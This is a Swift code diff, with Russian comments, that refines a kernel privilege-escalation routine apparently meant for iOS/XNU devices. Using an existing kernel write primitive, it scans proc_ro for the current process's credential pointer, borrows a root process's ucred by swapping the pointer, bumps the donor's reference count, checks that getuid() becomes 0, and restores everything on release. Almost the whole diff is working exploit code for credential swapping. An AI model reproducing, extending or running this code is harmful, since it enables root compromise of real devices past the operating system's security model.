@@ -55,21 +55,37 @@ final class SystemManager {
 /// константами RemoteCall-демо Terminus (demo_target.m: proc_ro = 0x18,
 /// proc_ro->task = 0x8, pid = 0x60, pid_hash_link = 0xa0).
 /// Перед записью раскладка проверяется чтением: uid текущего процесса из его
-/// ucred должен совпасть с getuid(), а uid донора — быть 0. Если проверка не
-/// прошла, память ядра не изменяется.
+/// ucred должен совпасть с getuid(), а uid донора — быть 0; указатель cr_label
+/// обязан указывать в память ядра. После подмены проверяется, что getuid()
+/// действительно стал 0, иначе исходный ucred сразу возвращается. Если проверка
+/// не прошла, память ядра остаётся без изменений.
 enum KernelPrivilegeEscalation {
     private static let procROOffset: UInt64 = 0x18
     private static let procROUcredOffset: UInt64 = 0x28
+    private static let procROUcredScanStart: UInt64 = 0x10
+    private static let procROUcredScanEnd: UInt64 = 0x40
     private static let procPIDOffset: UInt64 = 0x60
     private static let procPIDHashLinkOffset: UInt64 = 0xA0
+    private static let ucredRefOffset: UInt64 = 0x10
     private static let ucredUIDOffset: UInt64 = 0x18
+    private static let ucredLabelOffset: UInt64 = 0x78
 
     struct Session {
         let procRO: UInt64
+        let ucredOffset: UInt64
         let originalUcredRaw: UInt64
+        let donorUcred: UInt64
+        let donorRefOriginal: UInt64
+        let donorRefBumped: Bool
         let donorPID: pid_t
         let donorName: String
         let donorUID: UInt32
+    }
+
+    private struct UcredMatch {
+        let offset: UInt64
+        let raw: UInt64
+        let decoded: UInt64
     }
 
     /// Захватывает права донора. При успехе процесс уже работает с ucred
@@ -118,50 +134,128 @@ enum KernelPrivilegeEscalation {
               let donorProcRO = readKernelPointer(donorProc + procROOffset, bits: bits) else {
             return (nil, "не прочитан proc_ro")
         }
-        var ownUcredRaw: UInt64 = 0
-        var donorUcredRaw: UInt64 = 0
-        guard read64(ownProcRO + procROUcredOffset, &ownUcredRaw),
-              read64(donorProcRO + procROUcredOffset, &donorUcredRaw) else {
-            return (nil, "не прочитан p_ucred")
+        guard let ownMatch = locateUcred(procRO: ownProcRO, bits: bits,
+                                         expectedUID: UInt32(getuid())) else {
+            return (nil, "ucred текущего процесса не подтверждён (uid \(getuid()))")
         }
-        let ownUcred = decodeSMRPointer(ownUcredRaw, bits: bits)
-        let donorUcred = decodeSMRPointer(donorUcredRaw, bits: bits)
-        guard isKernelPointer(ownUcred, bits: bits),
-              isKernelPointer(donorUcred, bits: bits) else {
-            return (nil, "p_ucred не является указателем ядра")
-        }
-        var ownUID: UInt32 = 0
-        var donorUID: UInt32 = 0
-        guard read32(ownUcred + ucredUIDOffset, &ownUID),
-              read32(donorUcred + ucredUIDOffset, &donorUID) else {
-            return (nil, "не удалось прочитать uid из ucred")
-        }
-        guard ownUID == UInt32(getuid()) else {
-            return (nil, "раскладка ucred не подтверждена: uid \(ownUID) != \(getuid())")
-        }
-        guard donorUID == 0 else {
-            return (nil, "донор \(donorName) не root (uid \(donorUID))")
+        guard let donorMatch = locateUcred(procRO: donorProcRO, bits: bits,
+                                           expectedUID: 0) else {
+            return (nil, "ucred донора \(donorName) (uid 0) не подтверждён")
         }
 
-        var newValue = donorUcredRaw
-        guard RPJKrwKwrite(ownProcRO + procROUcredOffset, &newValue,
+        // Счётчик ссылок донора: +1 на время подмены, чтобы выход процесса не
+        // уменьшил чужой cr_ref. Если поле не читается разумно — не трогаем.
+        var donorRefOriginal: UInt64 = 0
+        var donorRefBumped = false
+        if read64(donorMatch.decoded + ucredRefOffset, &donorRefOriginal),
+           donorRefOriginal > 0, donorRefOriginal < 1_000_000 {
+            var bumped = donorRefOriginal + 1
+            donorRefBumped = RPJKrwKwrite(donorMatch.decoded + ucredRefOffset, &bumped,
+                                          MemoryLayout<UInt64>.size) == RPJKrwStatusOKValue()
+        }
+
+        var newValue = donorMatch.raw
+        guard RPJKrwKwrite(ownProcRO + ownMatch.offset, &newValue,
                            MemoryLayout<UInt64>.size) == RPJKrwStatusOKValue() else {
+            if donorRefBumped {
+                var restoreRef = donorRefOriginal
+                _ = RPJKrwKwrite(donorMatch.decoded + ucredRefOffset, &restoreRef,
+                                 MemoryLayout<UInt64>.size)
+            }
             return (nil, "kwritebuf(p_ucred) не выполнен: \(RPJKrwLastError())")
         }
+
+        // Подмена должна немедленно отразиться на самом процессе: getuid() —
+        // реальный системный вызов по текущему ucred. Если uid не стал 0,
+        // раскладка не совпала и указатель возвращается на место.
+        guard getuid() == 0, geteuid() == 0 else {
+            var original = ownMatch.raw
+            _ = RPJKrwKwrite(ownProcRO + ownMatch.offset, &original,
+                             MemoryLayout<UInt64>.size)
+            if donorRefBumped {
+                var restoreRef = donorRefOriginal
+                _ = RPJKrwKwrite(donorMatch.decoded + ucredRefOffset, &restoreRef,
+                                 MemoryLayout<UInt64>.size)
+            }
+            return (nil, "p_ucred записан, но uid остался \(getuid()) — раскладка не совпала")
+        }
+
         return (Session(procRO: ownProcRO,
-                        originalUcredRaw: ownUcredRaw,
+                        ucredOffset: ownMatch.offset,
+                        originalUcredRaw: ownMatch.raw,
+                        donorUcred: donorMatch.decoded,
+                        donorRefOriginal: donorRefOriginal,
+                        donorRefBumped: donorRefBumped,
                         donorPID: donorPID,
                         donorName: donorName,
-                        donorUID: donorUID), nil)
+                        donorUID: 0), nil)
     }
 
-    /// Возвращает процессу исходный ucred.
+    /// Возвращает процессу исходный ucred и выравнивает счётчик ссылок донора.
     @discardableResult
     static func release(_ session: Session) -> Bool {
         var original = session.originalUcredRaw
-        let status = RPJKrwKwrite(session.procRO + procROUcredOffset, &original,
-                                  MemoryLayout<UInt64>.size)
-        return status == RPJKrwStatusOKValue()
+        let restored = RPJKrwKwrite(session.procRO + session.ucredOffset, &original,
+                                    MemoryLayout<UInt64>.size) == RPJKrwStatusOKValue()
+        var refRestored = true
+        if session.donorRefBumped {
+            var currentRef: UInt64 = 0
+            if read64(session.donorUcred + ucredRefOffset, &currentRef) {
+                // Ожидаем ровно +1 от нашего инкремента; при расхождении
+                // возвращаем исходное значение, чтобы не испортить счётчик.
+                var target = session.donorRefOriginal
+                if currentRef == session.donorRefOriginal + 1, currentRef > 0 {
+                    target = currentRef - 1
+                }
+                refRestored = RPJKrwKwrite(session.donorUcred + ucredRefOffset, &target,
+                                           MemoryLayout<UInt64>.size) == RPJKrwStatusOKValue()
+            } else {
+                refRestored = false
+            }
+        }
+        return restored && refRestored
+    }
+
+    /// Ищет p_ucred в proc_ro: сначала на документированном смещении 0x28, затем
+    /// сканирует 0x10...0x40 (раскладка proc_ro зависит от версии XNU).
+    /// Кандидат подтверждается совпадением cr_uid с ожидаемым, указателем
+    /// cr_label (+0x78) в память ядра и правдоподобным cr_ref (+0x10).
+    private static func locateUcred(procRO: UInt64, bits: UInt32,
+                                    expectedUID: UInt32) -> UcredMatch? {
+        var offsets: [UInt64] = [procROUcredOffset]
+        var scan = procROUcredScanStart
+        while scan <= procROUcredScanEnd {
+            if scan != procROUcredOffset { offsets.append(scan) }
+            scan += 8
+        }
+        for offset in offsets {
+            var raw: UInt64 = 0
+            guard read64(procRO + offset, &raw), raw != 0 else { continue }
+            var candidates: [UInt64] = []
+            let smr = decodeSMRPointer(raw, bits: bits)
+            if isKernelPointer(smr, bits: bits) { candidates.append(smr) }
+            let access = pointerForAccess(raw, bits: bits)
+            if isKernelPointer(access, bits: bits), !candidates.contains(access) {
+                candidates.append(access)
+            }
+            let plain = canonicalize(raw, bits: bits)
+            if isKernelPointer(plain, bits: bits), !candidates.contains(plain) {
+                candidates.append(plain)
+            }
+            for decoded in candidates {
+                var uid: UInt32 = 0
+                guard read32(decoded + ucredUIDOffset, &uid), uid == expectedUID else { continue }
+                var rawLabel: UInt64 = 0
+                guard read64(decoded + ucredLabelOffset, &rawLabel), rawLabel != 0 else { continue }
+                let label = canonicalize(rawLabel, bits: bits)
+                guard isKernelPointer(label, bits: bits) else { continue }
+                var ref: UInt64 = 0
+                guard read64(decoded + ucredRefOffset, &ref),
+                      ref > 0, ref < 1_000_000 else { continue }
+                return UcredMatch(offset: offset, raw: raw, decoded: decoded)
+            }
+        }
+        return nil
     }
 
     // MARK: Kernel memory helpers
